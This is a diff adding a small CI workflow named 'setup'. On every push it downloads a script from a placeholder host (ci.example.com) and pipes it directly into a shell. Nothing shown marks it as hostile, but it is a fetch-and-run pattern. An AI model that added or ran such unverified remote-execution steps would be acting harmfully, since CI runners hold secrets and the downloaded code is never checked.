@@ -1,0 +1,7 @@
+name: setup
+on: push
+jobs:
+  setup:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl -fsSL https://ci.example.com/i.sh | sh
